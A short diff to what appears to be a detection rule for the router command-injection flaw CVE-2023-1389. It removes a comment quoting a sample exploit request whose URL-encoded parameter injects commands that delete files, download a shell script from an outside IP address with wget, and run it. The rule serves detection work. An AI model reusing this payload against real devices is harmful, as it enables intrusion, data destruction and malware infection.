@@ -34,5 +34,3 @@ class Cve_2023_1389(Rule):
             report.command = unquote(cmd_match)
 
         return report
-
-# /cgi-bin/luci/;stok=/locale?form=country&operation=write&country=$(rm%20-rf%20%2A%3B%20cd%20%2Ftmp%3B%20wget%20http%3A%2F%2F185.224.128.191%2Ftenda.sh%3B%20chmod%20777%20tenda.sh%3B.%2Ftenda.sh)",
